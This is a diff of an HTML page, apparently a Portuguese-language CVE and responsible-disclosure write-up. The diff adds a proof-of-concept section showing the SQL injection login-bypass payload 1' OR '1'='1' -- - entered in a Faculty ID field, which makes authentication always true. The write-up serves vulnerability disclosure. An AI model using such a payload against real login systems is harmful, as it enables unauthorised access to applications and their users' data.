@@ -211,6 +211,7 @@
     <a href="#cve">CVE Research Journey</a>
     <a href="#vulnerability">Vulnerability Overview</a>
     <a href="#codigo">Código Vulnerável</a>
+    <a href="#poc">PoC</a>
     <a href="#responsibledisclosure">Responsible Disclosure</a>
     <a href="#references">References</a>
     <a href="#conclusion">Conclusion</a>
@@ -261,6 +262,22 @@
   </code></pre>
   </div>
   <p style="text-align: justify;"> Como os valores de <strong>FID</strong> e <strong>Pass</strong> são inseridos diretamente na consulta SQL, um atacante pode injetar comandos SQL arbitrários e alterar a lógica de autenticação da   aplicação.</p>
+</section>
+
+<section id="poc"> 
+  <h2>Impacto</h2>
+  <h3>Faculty ID</h3>
+  <div class="code-box">
+  <pre><code>
+  <span class="variable">1' OR '1'='1' -- -</span>];
+  </code></pre>
+  </div>
+  <h3>Password</h3>
+  <div class="code-box">
+  <pre><code>
+  <span class="variable">x</span>];
+  </code></pre>
+  </div>
   <p style="text-align: justify;">Devido à manipulação da condição lógica, a consulta passava a retornar registros válidos independentemente da senha fornecida.</p>
   <p></p>
   <p style="text-align: justify;">Em outras palavras, a condição injetada transformava a expressão de autenticação em uma condição sempre verdadeira, permitindo o acesso indevido à aplicação.</p>
